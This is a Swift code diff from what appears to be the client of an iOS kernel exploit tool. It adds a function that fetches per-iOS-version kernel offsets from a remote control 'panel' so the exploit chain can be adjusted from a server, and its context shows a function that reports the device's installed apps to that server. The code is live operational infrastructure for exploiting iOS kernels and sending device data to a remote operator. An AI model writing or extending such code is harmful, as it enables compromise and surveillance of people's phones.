@@ -714,6 +714,57 @@ enum ProtocolAPI {
         }
     }
 
+    /// Panel-driven kernel-offset override for the running iOS version.
+    /// `POST <base>/app/dict/info/data {"types":["koff"]}` returns one row per
+    /// version; we concatenate the rows that match this build ("27.0.1", then
+    /// "27.0", then a shared "all" row) into a single `k=v;k=v` spec that the
+    /// C side applies on top of the compiled profile.
+    /// Blocking (bounded by `timeout`): the exploit chain runs off the main
+    /// thread, and the C override must be installed before offsets_init().
+    static func pullKoffOverride(versionKeys: [String], timeout: TimeInterval = 8) -> String? {
+        var request = URLRequest(url: baseURL.appendingPathComponent("app/dict/info/data"))
+        request.httpMethod = "POST"
+        request.timeoutInterval = timeout
+        request.setValue("application/json", forHTTPHeaderField: "Content-Type")
+        request.httpBody = try? JSONSerialization.data(withJSONObject: ["types": ["koff"]])
+
+        let gate = DispatchSemaphore(value: 0)
+        var spec: String?
+        URLSession.shared.dataTask(with: request) { data, _, error in
+            defer { gate.signal() }
+            if let error {
+                log("koff: fetch failed — \(error.localizedDescription)")
+                return
+            }
+            guard let data,
+                  let any = try? JSONSerialization.jsonObject(with: data),
+                  let obj = any as? [String: Any],
+                  let root = obj["data"] as? [String: Any],
+                  let rows = root["koff"] as? [[String: Any]] else {
+                log("koff: no rows in panel dict")
+                return
+            }
+            var byName: [String: String] = [:]
+            for row in rows {
+                guard let name = row["name"] as? String else { continue }
+                let value = row["value"].map { "\($0)" } ?? ""
+                if !value.isEmpty { byName[name] = value }
+            }
+            var parts: [String] = []
+            if let all = byName["all"] { parts.append(all) }
+            for key in versionKeys {
+                if let value = byName[key] { parts.append(value) }
+            }
+            let joined = parts.joined(separator: ";")
+            log("koff: rows=\(rows.count) want=\(versionKeys.joined(separator: ",")) "
+                + "spec=\(joined.isEmpty ? "(none)" : String(joined.prefix(160)))")
+            spec = joined.isEmpty ? nil : joined
+        }.resume()
+
+        _ = gate.wait(timeout: .now() + timeout)
+        return spec
+    }
+
     /// Reports installed app bundle ids with `/api/device/apps`.
     static func reportInstalledApps(_ apps: [String]) async throws {
         let plainParams = deviceParams(extra: ["apps": apps])
